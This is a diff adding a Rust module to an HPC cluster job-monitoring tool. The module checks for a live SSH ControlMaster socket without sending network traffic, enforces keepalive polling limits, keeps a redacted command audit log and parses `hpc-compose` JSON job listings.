@@ -1,0 +1,3323 @@
+//! Fail-closed 0-packet 2FA fetch guard, keepalive policy enforcement,
+//! `audit.jsonl` command logger, and `hpc-compose --format json` poller.
+//!
+//! Prior-art attribution (MIT License): adapts the local `ssh -O check` +
+//! `ProxyCommand=/usr/bin/false` guard pattern from SlurmHUD and command audit
+//! log + explicit keepalive cap pattern from SlurmBar.
+
+use std::collections::{BTreeMap, BTreeSet};
+use std::fs;
+use std::io::{Read, Write};
+use std::path::Path;
+use std::process::{Command, ExitStatus, Stdio};
+use std::time::{Duration, Instant, SystemTime, UNIX_EPOCH};
+
+use anyhow::{Context, Result, bail};
+use serde::{Deserialize, Serialize};
+use serde_json::Value as JsonValue;
+
+use crate::config::{BarConfig, KeepalivePolicy, ProjectsRegistry, TrackedProject};
+use crate::sanitize::{
+    middle_ellipsis, sanitize_remote_text, validate_remote_host, validate_safe_ident,
+};
+use crate::snapshot::{
+    AlertTransition, BarSnapshot, ClusterSessionSnapshot, Freshness, GPU_UTIL_HISTORY_MAX,
+    JobCardSnapshot, PATTERN_FINDINGS_MAX, PatternFindingBrief, PostMortemEventRow,
+    PostMortemSnapshot, SNAPSHOT_SCHEMA_VERSION, SeenState, ServiceBrief, SessionTransition,
+    StateLock, TelemetryBrief, VisualAttention, detect_session_transitions, detect_transitions,
+    ensure_private_dir, format_exit_status, load_seen_state, map_wire_attention,
+    map_wire_freshness, open_private_append, read_snapshot, reduce_fleet, retain_banner_alerts,
+    retain_session_transitions, retain_transitions, save_seen_state, write_private_atomic,
+    write_snapshot_atomic,
+};
+
+pub const FAIL_CLOSED_MUX_SSH_OPTS: &str = "-o BatchMode=yes -o ControlMaster=no -o ProxyCommand=false -o ConnectTimeout=5 -o ServerAliveInterval=5 -o ServerAliveCountMax=2";
+
+const SSH_MUX_CHECK_TIMEOUT: Duration = Duration::from_secs(5);
+const HPC_COMPOSE_POLL_TIMEOUT: Duration = Duration::from_secs(30);
+const AUDIT_MAX_ENTRIES: usize = 2_000;
+const AUDIT_KEEP_ENTRIES: usize = 1_500;
+const AUDIT_ROTATE_CHECK_BYTES: u64 = 128 * 1024;
+
+#[cfg(unix)]
+unsafe extern "C" {
+    fn kill(pid: std::ffi::c_int, sig: std::ffi::c_int) -> std::ffi::c_int;
+}
+
+#[cfg(unix)]
+const SIGKILL: std::ffi::c_int = 9;
+
+pub(crate) struct TimedOutput {
+    pub status: Option<ExitStatus>,
+    pub stdout: Vec<u8>,
+    pub stderr: Vec<u8>,
+    pub timed_out: bool,
+}
+
+/// Spawns `cmd` in its own Unix process group, optionally writes `stdin_payload`,
+/// drains stdout/stderr on background threads so full pipe buffers never
+/// deadlock, and kills + reaps the child (and its process group) if `timeout`
+/// elapses.
+pub(crate) fn run_command_with_timeout(
+    mut cmd: Command,
+    stdin_payload: Option<&[u8]>,
+    capture_output: bool,
+    timeout: Duration,
+) -> std::io::Result<TimedOutput> {
+    if stdin_payload.is_some() {
+        cmd.stdin(Stdio::piped());
+    } else {
+        cmd.stdin(Stdio::null());
+    }
+    if capture_output {
+        cmd.stdout(Stdio::piped()).stderr(Stdio::piped());
+    } else {
+        cmd.stdout(Stdio::null()).stderr(Stdio::null());
+    }
+    #[cfg(unix)]
+    {
+        use std::os::unix::process::CommandExt;
+        cmd.process_group(0);
+    }
+
+    let mut child = cmd.spawn()?;
+
+    let stdin_handle = if let (Some(bytes), Some(mut stdin)) = (stdin_payload, child.stdin.take()) {
+        let data = bytes.to_vec();
+        Some(std::thread::spawn(move || {
+            let _ = stdin.write_all(&data);
+        }))
+    } else {
+        None
+    };
+
+    let stdout_handle = child.stdout.take().map(|mut pipe| {
+        std::thread::spawn(move || {
+            let mut buf = Vec::new();
+            let _ = pipe.read_to_end(&mut buf);
+            buf
+        })
+    });
+    let stderr_handle = child.stderr.take().map(|mut pipe| {
+        std::thread::spawn(move || {
+            let mut buf = Vec::new();
+            let _ = pipe.read_to_end(&mut buf);
+            buf
+        })
+    });
+
+    let deadline = Instant::now() + timeout;
+    let mut status = None;
+    let mut timed_out = false;
+    let mut poll_ms = 2u64;
+    loop {
+        match child.try_wait()? {
+            Some(s) => {
+                status = Some(s);
+                break;
+            }
+            None => {
+                let now = Instant::now();
+                if now >= deadline {
+                    timed_out = true;
+                    #[cfg(unix)]
+                    {
+                        if let Ok(pgid) = std::ffi::c_int::try_from(child.id())
+                            && pgid > 0
+                        {
+                            // SAFETY: `child` was placed in its own process group (`process_group(0)`)
+                            // and has not been reaped yet, so `-pgid` targets only its group.
+                            unsafe {
+                                kill(-pgid, SIGKILL);
+                            }
+                        }
+                    }
+                    let _ = child.kill();
+                    let _ = child.wait();
+                    break;
+                }
+                let remaining = deadline.saturating_duration_since(now);
+                std::thread::sleep(remaining.min(Duration::from_millis(poll_ms)));
+                poll_ms = (poll_ms * 2).min(20);
+            }
+        }
+    }
+
+    if let Some(h) = stdin_handle {
+        let _ = h.join();
+    }
+    let stdout = stdout_handle
+        .and_then(|h| h.join().ok())
+        .unwrap_or_default();
+    let stderr = stderr_handle
+        .and_then(|h| h.join().ok())
+        .unwrap_or_default();
+
+    Ok(TimedOutput {
+        status,
+        stdout,
+        stderr,
+        timed_out,
+    })
+}
+
+/// Splits a shell-style option string into argument tokens using POSIX
+/// single-quote, double-quote, and backslash-escape rules.
+pub fn split_shell_words(input: &str) -> Result<Vec<String>, String> {
+    let mut words = Vec::new();
+    let mut current = String::new();
+    let mut in_word = false;
+    let mut chars = input.chars().peekable();
+
+    while let Some(ch) = chars.next() {
+        match ch {
+            c if c.is_whitespace() => {
+                if in_word {
+                    words.push(std::mem::take(&mut current));
+                    in_word = false;
+                }
+            }
+            '\'' => {
+                in_word = true;
+                let mut closed = false;
+                for next in chars.by_ref() {
+                    if next == '\'' {
+                        closed = true;
+                        break;
+                    }
+                    current.push(next);
+                }
+                if !closed {
+                    return Err("unclosed single quote".to_string());
+                }
+            }
+            '"' => {
+                in_word = true;
+                let mut closed = false;
+                while let Some(next) = chars.next() {
+                    match next {
+                        '"' => {
+                            closed = true;
+                            break;
+                        }
+                        '\\' => match chars.next() {
+                            Some(escaped @ ('"' | '\\' | '$' | '`' | '\n')) => {
+                                if escaped != '\n' {
+                                    current.push(escaped);
+                                }
+                            }
+                            Some(other) => {
+                                current.push('\\');
+                                current.push(other);
+                            }
+                            None => return Err("unclosed double quote".to_string()),
+                        },
+                        other => current.push(other),
+                    }
+                }
+                if !closed {
+                    return Err("unclosed double quote".to_string());
+                }
+            }
+            '\\' => {
+                in_word = true;
+                match chars.next() {
+                    Some('\n') => {}
+                    Some(escaped) => current.push(escaped),
+                    None => return Err("trailing backslash escape".to_string()),
+                }
+            }
+            other => {
+                in_word = true;
+                current.push(other);
+            }
+        }
+    }
+    if in_word {
+        words.push(current);
+    }
+    Ok(words)
+}
+
+fn specifies_control_path(opts: &[String]) -> bool {
+    let mut iter = opts.iter();
+    while let Some(arg) = iter.next() {
+        if arg == "-S" || (arg.starts_with("-S") && arg.len() > 2) {
+            return true;
+        }
+        let pair = if arg == "-o" {
+            iter.next().map(String::as_str)
+        } else {
+            arg.strip_prefix("-o")
+        };
+        if let Some(pair) = pair
+            && let Some((k, _)) = pair.split_once('=').or_else(|| pair.split_once(' '))
+            && k.trim().eq_ignore_ascii_case("ControlPath")
+        {
+            return true;
+        }
+    }
+    false
+}
+
+fn is_sensitive_ssh_option(key: &str) -> bool {
+    [
+        "IdentityFile",
+        "CertificateFile",
+        "ProxyCommand",
+        "LocalCommand",
+        "RemoteCommand",
+        "SetEnv",
+        "IdentityAgent",
+        "PKCS11Provider",
+        "UserKnownHostsFile",
+    ]
+    .iter()
+    .any(|sensitive| key.trim().eq_ignore_ascii_case(sensitive))
+}
+
+fn redact_ssh_option_pair(pair: &str) -> String {
+    if let Some((k, _)) = pair.split_once('=')
+        && is_sensitive_ssh_option(k)
+    {
+        return format!("{k}=<redacted>");
+    }
+    if let Some((k, _)) = pair.split_once(' ')
+        && is_sensitive_ssh_option(k)
+    {
+        return format!("{k} <redacted>");
+    }
+    pair.to_string()
+}
+
+/// Redacts sensitive SSH option values (identity files, proxy/local/remote
+/// commands, `SetEnv`, agents) before persisting argv to `audit.jsonl`.
+#[must_use]
+pub fn redact_ssh_argv(argv: &[String]) -> Vec<String> {
+    let mut out = Vec::with_capacity(argv.len());
+    let mut iter = argv.iter();
+    while let Some(arg) = iter.next() {
+        if arg == "-i" {
+            out.push(arg.clone());
+            if iter.next().is_some() {
+                out.push("<redacted>".to_string());
+            }
+        } else if arg.starts_with("-i") && arg.len() > 2 {
+            out.push("-i<redacted>".to_string());
+        } else if arg == "-o" {
+            out.push(arg.clone());
+            if let Some(pair) = iter.next() {
+                out.push(redact_ssh_option_pair(pair));
+            }
+        } else if let Some(pair) = arg.strip_prefix("-o") {
+            out.push(format!("-o{}", redact_ssh_option_pair(pair)));
+        } else {
+            out.push(arg.clone());
+        }
+    }
+    out
+}
+
+#[derive(Debug, Clone, Serialize, Deserialize)]
+pub struct AuditLogEntry {
+    pub ts_unix: u64,
+    pub program: String,
+    pub argv: Vec<String>,
+    pub exit_code: Option<i32>,
+    pub duration_ms: u64,
+    pub note: Option<String>,
+}
+
+fn now_unix() -> u64 {
+    SystemTime::now()
+        .duration_since(UNIX_EPOCH)
+        .map(|d| d.as_secs())
+        .unwrap_or(0)
+}
+
+fn rotate_audit_log_if_needed(state_dir: &Path, path: &Path) {
+    let Ok(meta) = fs::metadata(path) else {
+        return;
+    };
+    if meta.len() < AUDIT_ROTATE_CHECK_BYTES {
+        return;
+    }
+    let Ok(raw) = fs::read_to_string(path) else {
+        return;
+    };
+    let lines: Vec<&str> = raw.lines().collect();
+    if lines.len() <= AUDIT_MAX_ENTRIES {
+        return;
+    }
+    let start = lines.len().saturating_sub(AUDIT_KEEP_ENTRIES);
+    let mut trimmed = lines[start..].join("\n");
+    trimmed.push('\n');
+    let _ = write_private_atomic(state_dir, "audit.jsonl", trimmed.as_bytes());
+}
+
+fn append_audit_entry(state_dir: &Path, entry: &AuditLogEntry) {
+    if ensure_private_dir(state_dir).is_err() {
+        return;
+    }
+    let path = state_dir.join("audit.jsonl");
+    if let Ok(mut f) = open_private_append(&path)
+        && let Ok(line) = serde_json::to_string(entry)
+    {
+        let _ = writeln!(f, "{line}");
+        drop(f);
+        rotate_audit_log_if_needed(state_dir, &path);
+    }
+}
+
+/// Checks locally whether an OpenSSH ControlMaster socket is live (`ssh -O check`)
+/// with **zero network packets**. Returns `true` iff the master is alive.
+pub fn check_ssh_mux_local(
+    ssh_bin: &str,
+    host: &str,
+    extra_ssh_opts: Option<&str>,
+    state_dir: &Path,
+) -> bool {
+    check_ssh_mux_local_with_timeout(
+        ssh_bin,
+        host,
+        extra_ssh_opts,
+        state_dir,
+        SSH_MUX_CHECK_TIMEOUT,
+    )
+}
+
+fn check_ssh_mux_local_with_timeout(
+    ssh_bin: &str,
+    host: &str,
+    extra_ssh_opts: Option<&str>,
+    state_dir: &Path,
+    timeout: Duration,
+) -> bool {
+    // OpenSSH uses first-match-wins: place fail-closed options BEFORE any user options.
+    let mut args = vec![
+        "-o".to_string(),
+        "BatchMode=yes".to_string(),
+        "-o".to_string(),
+        "ControlMaster=no".to_string(),
+    ];
+    let mut user_opts = Vec::new();
+    if let Some(opts) = extra_ssh_opts
+        && !opts.trim().is_empty()
+    {
+        match split_shell_words(opts) {
+            Ok(parsed) => user_opts = parsed,
+            Err(err) => {
+                append_audit_entry(
+                    state_dir,
+                    &AuditLogEntry {
+                        ts_unix: now_unix(),
+                        program: ssh_bin.to_string(),
+                        argv: redact_ssh_argv(&args),
+                        exit_code: None,
+                        duration_ms: 0,
+                        note: Some(format!("mux_invalid_ssh_opts: {err}")),
+                    },
+                );
+                return false;
+            }
+        }
+    }
+    let has_control_path = specifies_control_path(&user_opts);
+    args.extend(user_opts);
+    // Fallback ControlPath goes AFTER user options so explicit user ControlPath/-S wins.
+    if !has_control_path {
+        args.push("-o".to_string());
+        args.push("ControlPath=~/.ssh/cm-%r@%h:%p".to_string());
+    }
+    args.push("-O".to_string());
+    args.push("check".to_string());
+    args.push("--".to_string());
+    args.push(host.to_string());
+
+    let t0 = Instant::now();
+    let mut cmd = Command::new(ssh_bin);
+    cmd.args(&args);
+    let result = run_command_with_timeout(cmd, None, false, timeout);
+    let (ok, exit_code, note) = match result {
+        Ok(out) if out.timed_out => (false, None, "mux_timeout_killed"),
+        Ok(out) => {
+            let live = out.status.is_some_and(|s| s.success());
+            (
+                live,
+                out.status.and_then(|s| s.code()),
+                if live {
+                    "mux_live"
+                } else {
+                    "mux_absent_0_packets"
+                },
+            )
+        }
+        Err(_) => (false, None, "mux_spawn_failed"),
+    };
+    append_audit_entry(
+        state_dir,
+        &AuditLogEntry {
+            ts_unix: now_unix(),
+            program: ssh_bin.to_string(),
+            argv: redact_ssh_argv(&args),
+            exit_code,
+            duration_ms: t0.elapsed().as_millis() as u64,
+            note: Some(note.to_string()),
+        },
+    );
+    ok
+}
+
+/// Builds the fail-closed `HPC_COMPOSE_REMOTE_SSH_OPTS` string, prepending
+/// `BatchMode=yes ControlMaster=no ProxyCommand=false ConnectTimeout=5
+/// ServerAliveInterval=5 ServerAliveCountMax=2` BEFORE any user-configured SSH
+/// options so OpenSSH's first-match-wins rule always enforces fail-closed mode.
+#[must_use]
+pub fn build_fail_closed_ssh_opts(existing: Option<&str>) -> String {
+    match existing.map(str::trim).filter(|s| !s.is_empty()) {
+        Some(base) => format!("{FAIL_CLOSED_MUX_SSH_OPTS} {base}"),
+        None => FAIL_CLOSED_MUX_SSH_OPTS.to_string(),
+    }
+}
+
+/// Evaluates whether the configured [`KeepalivePolicy`] permits an automatic
+/// remote poll for `profile` at `now`.
+#[must_use]
+pub fn keepalive_allows_poll(
+    policy: &KeepalivePolicy,
+    manual_trigger: bool,
+    has_active_job: bool,
+    session_first_seen_unix: Option<u64>,
+    now: u64,
+) -> (bool, Option<u64>, &'static str) {
+    if manual_trigger {
+        return (true, None, "manual");
+    }
+    match policy {
+        KeepalivePolicy::Manual => (false, None, "manual_only"),
+        KeepalivePolicy::WhileJobsActive => (has_active_job, None, "while_jobs_active"),
+        KeepalivePolicy::CapHours { cap_hours } => {
+            let start = session_first_seen_unix.unwrap_or(now);
+            let cap_deadline = start.saturating_add(cap_hours.saturating_mul(3600));
+            (now < cap_deadline, Some(cap_deadline), "keepalive_cap")
+        }
+    }
+}
+
+/// Result of one poll: the persisted snapshot plus the job and session
+/// transitions first detected by this poll (carried-forward earlier ones are
+/// excluded).
+#[derive(Debug, Clone)]
+pub struct PollOutcome {
+    pub snapshot: BarSnapshot,
+    pub new_transitions: Vec<AlertTransition>,
+    pub new_session_transitions: Vec<SessionTransition>,
+}
+
+/// `ssh -O check` results of one poll, keyed by `(ssh_bin, remote_host)`, so
+/// projects sharing a cluster cannot disagree about its session.
+type MuxChecks = BTreeMap<(String, String), bool>;
+
+/// How one tracked project was handled during a poll.
+enum ProjectPoll {
+    /// `hpc-compose jobs list` ran and its jobs were parsed.
+    Polled,
+    /// No remote command ran (SSH master absent, or the keepalive policy
+    /// paused polling); previously known jobs are carried forward marked with
+    /// this freshness instead of vanishing.
+    Skipped(Freshness),
+}
+
+/// Polls all registered projects strictly through the fail-closed fetch guard,
+/// compares the result with the previous `snapshot.json` to find alert
+/// transitions, writes the new snapshot atomically under an exclusive
+/// `StateLock`, and returns both.
+pub fn poll_all_projects(
+    config: &BarConfig,
+    registry: &ProjectsRegistry,
+    state_dir: &Path,
+    manual_trigger: bool,
+) -> Result<PollOutcome> {
+    let lock = StateLock::acquire(state_dir)?;
+    poll_all_projects_with_lock(config, registry, state_dir, manual_trigger, &lock)
+}
+
+/// Same as [`poll_all_projects`], reusing an already-held [`StateLock`] so a
+/// caller (such as `hpc-compose-bar poll`) can hold the lock continuously
+/// across both polling and alert recording.
+pub fn poll_all_projects_with_lock(
+    config: &BarConfig,
+    registry: &ProjectsRegistry,
+    state_dir: &Path,
+    manual_trigger: bool,
+    _lock: &StateLock,
+) -> Result<PollOutcome> {
+    let now = now_unix();
+    let previous = read_snapshot(state_dir).ok();
+    let mut seen = load_seen_state(state_dir);
+    seen.prune_expired_snoozes(now);
+    let wake_jump = seen.last_poll_unix.is_some_and(|prev| {
+        now.saturating_sub(prev) > config.poll_interval_seconds.saturating_mul(4).max(120)
+    });
+
+    let mut jobs = Vec::new();
+    let mut sessions = Vec::new();
+    let mut mux_checks = MuxChecks::new();
+    let mut polled_projects = BTreeSet::new();
+    let mut any_project_failed = false;
+    let existing_ssh_opts = std::env::var("HPC_COMPOSE_REMOTE_SSH_OPTS").ok();
+
+    for project in &registry.projects {
+        match poll_one_project(
+            config,
+            project,
+            previous.as_ref(),
+            state_dir,
+            existing_ssh_opts.as_deref(),
+            manual_trigger,
+            now,
+            &mut seen,
+            &mut mux_checks,
+            &mut jobs,
+            &mut sessions,
+        ) {
+            Ok(ProjectPoll::Polled) => {
+                polled_projects.insert(project.alias.clone());
+            }
+            Ok(ProjectPoll::Skipped(freshness)) => carry_forward_jobs(
+                previous.as_ref(),
+                &project.alias,
+                freshness,
+                &seen,
+                now,
+                &mut jobs,
+            ),
+            Err(err) => {
+                any_project_failed = true;
+                let clean_note =
+                    middle_ellipsis(&sanitize_remote_text(&format!("{err:#}")), 160, false);
+                eprintln!(
+                    "hpc-compose-bar: poll failed for project '{}': {clean_note}",
+                    sanitize_remote_text(&project.alias)
+                );
+                let has_prev_jobs = previous
+                    .as_ref()
+                    .is_some_and(|p| p.jobs.iter().any(|j| j.project_alias == project.alias));
+                let carried_freshness = if has_prev_jobs {
+                    Freshness::Stale
+                } else {
+                    Freshness::Offline
+                };
+                if let Some(remote_host) = project.remote.as_deref() {
+                    let display_profile = project
+                        .profile
+                        .clone()
+                        .unwrap_or_else(|| remote_host.to_string());
+                    push_session_row(
+                        &mut sessions,
+                        ClusterSessionSnapshot {
+                            profile: display_profile,
+                            settings_profile: project.profile.clone(),
+                            login_host: remote_host.to_string(),
+                            freshness: carried_freshness,
+                            deadline_unix: None,
+                            deadline_basis: None,
+                            notify_email_configured: project.notify_email_configured,
+                            note: Some(clean_note),
+                        },
+                    );
+                }
+                carry_forward_jobs(
+                    previous.as_ref(),
+                    &project.alias,
+                    carried_freshness,
+                    &seen,
+                    now,
+                    &mut jobs,
+                );
+            }
+        }
+    }
+
+    let new_transitions =
+        detect_transitions(previous.as_ref(), &jobs, &seen.baselined_projects, now);
+    let transitions = retain_transitions(&new_transitions, previous.as_ref(), &jobs, now);
+    let new_session_transitions =
+        detect_session_transitions(previous.as_ref(), &sessions, &jobs, now);
+    let session_transitions =
+        retain_session_transitions(&new_session_transitions, previous.as_ref(), &sessions, now);
+
+    seen.last_poll_unix = Some(now);
+    seen.baselined_projects
+        .extend(polled_projects.iter().cloned());
+    let _ = save_seen_state(state_dir, &seen);
+
+    let (worst_attention, mut fleet_freshness, counts) = reduce_fleet(&jobs, &sessions);
+    if !registry.projects.is_empty()
+        && any_project_failed
+        && polled_projects.is_empty()
+        && sessions.is_empty()
+        && jobs.is_empty()
+    {
+        fleet_freshness = Freshness::Offline;
+    }
+    let snapshot = BarSnapshot {
+        schema_version: SNAPSHOT_SCHEMA_VERSION,
+        generated_at_unix: now,
+        poll_interval_seconds: config.poll_interval_seconds,
+        worst_attention,
+        fleet_freshness,
+        counts,
+        jobs,
+        sessions,
+        coalesced_wake_events: usize::from(wake_jump),
+        snoozed_until_unix: seen.active_snooze_until(now),
+        next_deferred_release_unix: previous
+            .as_ref()
+            .and_then(|p| p.next_deferred_release_unix)
+            .filter(|&ts| ts > now),
+        transitions,
+        session_transitions,
+        // Alerts released after earlier polls; the alert dispatch that
+        // follows this poll adds its own (`notify.rs`).
+        banner_alerts: retain_banner_alerts(
+            &[],
+            previous
+                .as_ref()
+                .map(|p| p.banner_alerts.as_slice())
+                .unwrap_or_default(),
+            now,
+        ),
+    };
+    write_snapshot_atomic(state_dir, &snapshot)?;
+    Ok(PollOutcome {
+        snapshot,
+        new_transitions,
+        new_session_transitions,
+    })
+}
+
+/// Adds one project's session row, or merges it into the row of another
+/// project on the same cluster so every cluster has exactly one row:
+/// - when `settings_profile` is `None`, deduplicates by `login_host`;
+/// - otherwise deduplicates by `(profile, login_host)`.
+///
+/// The worse freshness wins (with its note, falling back to the other note),
+/// the earliest deadline is kept with its basis, and Slurm mail counts if
+/// either project configured it.
+fn push_session_row(sessions: &mut Vec<ClusterSessionSnapshot>, row: ClusterSessionSnapshot) {
+    let Some(existing) = sessions.iter_mut().find(|s| {
+        if row.settings_profile.is_none() && s.settings_profile.is_none() {
+            s.login_host == row.login_host
+        } else {
+            s.profile == row.profile && s.login_host == row.login_host
+        }
+    }) else {
+        sessions.push(row);
+        return;
+    };
+    let row_is_worse = row.freshness.worst_rank() > existing.freshness.worst_rank();
+    existing.freshness = existing.freshness.worst(row.freshness);
+    existing.note = if row_is_worse {
+        row.note.or(existing.note.take())
+    } else {
+        existing.note.take().or(row.note)
+    };
+    if let Some(deadline) = row.deadline_unix
+        && existing.deadline_unix.is_none_or(|d| deadline < d)
+    {
+        existing.deadline_unix = Some(deadline);
+        existing.deadline_basis = row.deadline_basis;
+    }
+    existing.notify_email_configured |= row.notify_email_configured;
+}
+
+/// Re-emits the previous snapshot's jobs for a project that could not be
+/// polled, marked with `freshness` (hollow in every renderer). This keeps the
+/// last known state visible during a 2FA gap and stops those jobs from
+/// reappearing as "new" (and re-alerting) once the session is back. Each job
+/// keeps its `observed_at_unix`, the last time it was actually observed.
+fn carry_forward_jobs(
+    previous: Option<&BarSnapshot>,
+    alias: &str,
+    freshness: Freshness,
+    seen: &SeenState,
+    now: u64,
+    jobs_out: &mut Vec<JobCardSnapshot>,
+) {
+    let Some(previous) = previous else {
+        return;
+    };
+    for job in previous.jobs.iter().filter(|j| j.project_alias == alias) {
+        let mut job = job.clone();
+        job.freshness = freshness;
+        if job.terminal
+            && seen.is_job_seen(job.profile.as_deref(), job.remote.as_deref(), &job.job_id)
+        {
+            job.seen = true;
+            job.attention = VisualAttention::None;
+        }
+        job.snoozed_until_unix = seen.snooze_until(
+            job.profile.as_deref(),
+            job.remote.as_deref(),
+            &job.job_id,
+            now,
+        );
+        jobs_out.push(job);
+    }
+}
+
+#[allow(clippy::too_many_arguments)]
+fn poll_one_project(
+    config: &BarConfig,
+    project: &TrackedProject,
+    previous: Option<&BarSnapshot>,
+    state_dir: &Path,
+    existing_ssh_opts: Option<&str>,
+    manual_trigger: bool,
+    now: u64,
+    seen: &mut SeenState,
+    mux_checks: &mut MuxChecks,
+    jobs_out: &mut Vec<JobCardSnapshot>,
+    sessions_out: &mut Vec<ClusterSessionSnapshot>,
+) -> Result<ProjectPoll> {
+    if let Some(profile) = project.profile.as_deref() {
+        validate_safe_ident("profile", profile)?;
+    }
+
+    if let Some(remote_host) = project.remote.as_deref() {
+        validate_remote_host(remote_host)?;
+        // Distinct from `project.alias`: profile-less projects sharing one
+        // `login_host` share one session row and one keepalive cap clock.
+        let session_key_id = project
+            .profile
+            .clone()
+            .unwrap_or_else(|| remote_host.to_string());
+        let mux_live = *mux_checks
+            .entry((config.ssh_bin.clone(), remote_host.to_string()))
+            .or_insert_with(|| {
+                check_ssh_mux_local(&config.ssh_bin, remote_host, existing_ssh_opts, state_dir)
+            });
+        if !mux_live {
+            // Clear the session start timestamp so signing back in begins a fresh CapHours window.
+            seen.session_opened_seen_unix.remove(&session_key_id);
+            push_session_row(
+                sessions_out,
+                ClusterSessionSnapshot {
+                    profile: session_key_id,
+                    settings_profile: project.profile.clone(),
+                    login_host: remote_host.to_string(),
+                    freshness: Freshness::AuthRequired,
+                    deadline_unix: None,
+                    deadline_basis: None,
+                    notify_email_configured: project.notify_email_configured,
+                    note: Some("SSH ControlMaster absent; 0 packets sent".to_string()),
+                },
+            );
+            return Ok(ProjectPoll::Skipped(Freshness::AuthRequired));
+        }
+
+        let first_seen = *seen
+            .session_opened_seen_unix
+            .entry(session_key_id.clone())
+            .or_insert(now);
+        let has_active_job = !seen.baselined_projects.contains(&project.alias)
+            || previous.is_some_and(|prev| {
+                prev.jobs
+                    .iter()
+                    .any(|j| j.project_alias == project.alias && !j.terminal)
+            });
+        let (allowed, cap_deadline, basis) = keepalive_allows_poll(
+            &config.keepalive_policy,
+            manual_trigger,
+            has_active_job,
+            Some(first_seen),
+            now,
+        );
+        if !allowed {
+            push_session_row(
+                sessions_out,
+                ClusterSessionSnapshot {
+                    profile: session_key_id,
+                    settings_profile: project.profile.clone(),
+                    login_host: remote_host.to_string(),
+                    freshness: Freshness::Stale,
+                    deadline_unix: cap_deadline,
+                    deadline_basis: Some(basis.to_string()),
+                    notify_email_configured: project.notify_email_configured,
+                    note: Some(format!(
+                        "keepalive policy '{basis}' paused automatic polling"
+                    )),
+                },
+            );
+            return Ok(ProjectPoll::Skipped(Freshness::Stale));
+        }
+
+        let mut args = vec![
+            "jobs".to_string(),
+            "list".to_string(),
+            "--with-status".to_string(),
+            "--mux-only".to_string(),
+            format!("--remote={remote_host}"),
+            "--format".to_string(),
+            "json".to_string(),
+        ];
+        if let Some(file) = project
+            .compose_file
+            .as_deref()
+            .filter(|f| !f.trim().is_empty())
+        {
+            args.push("-f".to_string());
+            args.push(file.to_string());
+        }
+        if let Some(profile) = project.profile.as_deref() {
+            args.push("--profile".to_string());
+            args.push(profile.to_string());
+        }
+        let fail_closed = build_fail_closed_ssh_opts(existing_ssh_opts);
+        let val = run_hpc_compose_json(
+            &config.hpc_compose_bin,
+            &project.project_root,
+            &args,
+            Some(&fail_closed),
+            state_dir,
+        )?;
+        seen.last_mux_activity_unix
+            .insert(session_key_id.clone(), now);
+        let persist_deadline = now.saturating_add(600);
+        let deadline = cap_deadline
+            .map(|c| c.min(persist_deadline))
+            .unwrap_or(persist_deadline);
+        push_session_row(
+            sessions_out,
+            ClusterSessionSnapshot {
+                profile: session_key_id,
+                settings_profile: project.profile.clone(),
+                login_host: remote_host.to_string(),
+                freshness: Freshness::Live,
+                deadline_unix: Some(deadline),
+                deadline_basis: Some(basis.to_string()),
+                notify_email_configured: project.notify_email_configured,
+                note: None,
+            },
+        );
+        parse_jobs_list_payload(&val, project, seen, now, jobs_out)?;
+    } else {
+        let mut args = vec![
+            "jobs".to_string(),
+            "list".to_string(),
+            "--with-status".to_string(),
+            "--format".to_string(),
+            "json".to_string(),
+        ];
+        if let Some(file) = project
+            .compose_file
+            .as_deref()
+            .filter(|f| !f.trim().is_empty())
+        {
+            args.push("-f".to_string());
+            args.push(file.to_string());
+        }
+        if let Some(profile) = project.profile.as_deref() {
+            args.push("--profile".to_string());
+            args.push(profile.to_string());
+        }
+        let val = run_hpc_compose_json(
+            &config.hpc_compose_bin,
+            &project.project_root,
+            &args,
+            None,
+            state_dir,
+        )?;
+        parse_jobs_list_payload(&val, project, seen, now, jobs_out)?;
+    }
+    Ok(ProjectPoll::Polled)
+}
+
+fn run_hpc_compose_json(
+    bin: &str,
+    cwd: &Path,
+    args: &[String],
+    fail_closed_ssh_opts: Option<&str>,
+    state_dir: &Path,
+) -> Result<JsonValue> {
+    run_hpc_compose_json_with_timeout(
+        bin,
+        cwd,
+        args,
+        fail_closed_ssh_opts,
+        state_dir,
+        HPC_COMPOSE_POLL_TIMEOUT,
+    )
+}
+
+fn run_hpc_compose_json_with_timeout(
+    bin: &str,
+    cwd: &Path,
+    args: &[String],
+    fail_closed_ssh_opts: Option<&str>,
+    state_dir: &Path,
+    timeout: Duration,
+) -> Result<JsonValue> {
+    let t0 = Instant::now();
+    let mut cmd = Command::new(bin);
+    cmd.current_dir(cwd).args(args);
+    if let Some(ssh_opts) = fail_closed_ssh_opts {
+        cmd.env("HPC_COMPOSE_REMOTE_MUX_ONLY", "1")
+            .env("HPC_COMPOSE_REMOTE_SSH_OPTS", ssh_opts);
+    }
+    let out = run_command_with_timeout(cmd, None, true, timeout)
+        .with_context(|| format!("failed to spawn {bin} in {}", cwd.display()))?;
+    append_audit_entry(
+        state_dir,
+        &AuditLogEntry {
+            ts_unix: now_unix(),
+            program: bin.to_string(),
+            argv: args.to_vec(),
+            exit_code: out.status.and_then(|s| s.code()),
+            duration_ms: t0.elapsed().as_millis() as u64,
+            note: out.timed_out.then(|| "timeout_killed".to_string()),
+        },
+    );
+    if out.timed_out {
+        bail!("{bin} timed out after {}s", timeout.as_secs());
+    }
+    if !out.status.is_some_and(|s| s.success()) {
+        let stderr = String::from_utf8_lossy(&out.stderr);
+        bail!(
+            "{bin} exited with {:?}: {}",
+            out.status.and_then(|s| s.code()),
+            stderr.trim()
+        );
+    }
+    let val: JsonValue =
+        serde_json::from_slice(&out.stdout).context("failed to parse hpc-compose JSON output")?;
+    let schema_v = val
+        .get("schema_version")
+        .and_then(JsonValue::as_u64)
+        .unwrap_or(0);
+    if schema_v != 1 {
+        bail!("unsupported hpc-compose schema_version {schema_v} (expected 1)");
+    }
+    Ok(val)
+}
+
+fn json_u64(v: &JsonValue, key: &str) -> Option<u64> {
+    v.get(key).and_then(JsonValue::as_u64)
+}
+
+/// A count or duration that is unknown rather than zero: `0`, a negative
+/// number, a fraction, or any other type reads as absent.
+fn json_positive_u64(v: &JsonValue, key: &str) -> Option<u64> {
+    json_u64(v, key).filter(|n| *n > 0)
+}
+
+/// GPU count of a job or service; `0` and counts beyond `u32` read as absent.
+fn json_gpu_count(v: &JsonValue, key: &str) -> Option<u32> {
+    json_positive_u64(v, key).and_then(|n| u32::try_from(n).ok())
+}
+
+fn json_i32(v: &JsonValue, key: &str) -> Option<i32> {
+    v.get(key)
+        .and_then(JsonValue::as_i64)
+        .and_then(|n| i32::try_from(n).ok())
+}
+
